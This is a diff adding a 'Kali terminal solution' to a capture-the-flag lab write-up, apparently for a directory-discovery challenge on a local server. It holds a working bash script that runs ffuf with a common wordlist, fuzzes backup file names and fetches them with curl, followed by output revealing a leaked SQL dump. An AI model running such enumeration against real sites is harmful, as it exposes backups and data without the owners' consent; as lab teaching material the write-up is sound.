@@ -147,6 +147,39 @@ $ python3 solves/s02_dirs.py
 
 **Why it works:** "Forbidden" on a directory usually means *directory listing* is disabled, not that the files inside are protected. Access control has to be per resource.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s02 -->
+_File: `challenges/web/scripts/lab/solves/s02_dirs.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 02 Directory discovery from a Kali terminal: ffuf with dirb's common.txt (403 = exists), then backup names inside.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+ffuf -s -u $T/FUZZ/ -w /usr/share/dirb/wordlists/common.txt -mc 200,301,401,403 | head -5
+printf '%s\n' db backup config site data dump > /tmp/wk/w02.words
+ffuf -s -u $T/backup/FUZZ -w /tmp/wk/w02.words:FUZZ -e .bak,.old,.zip,.sql,.sql.bak,.txt -mc 200 | tee /tmp/wk/w02.hits
+for f in $(cat /tmp/wk/w02.hits); do curl -s "$T/backup/$f"; done | tee /tmp/wk/w02 | head -3
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w02 | head -1)"
+```
+<!-- END demo-kali s02 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s02 -->
+```text
+$ bash solves/s02_dirs.sh
+backup
+db.sql.bak
+-- dump
+INSERT INTO secrets VALUES ('FLAG{403_means_it_exists}');
+[+] FLAG: FLAG{403_means_it_exists}
+```
+<!-- END demo-kali-output s02 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
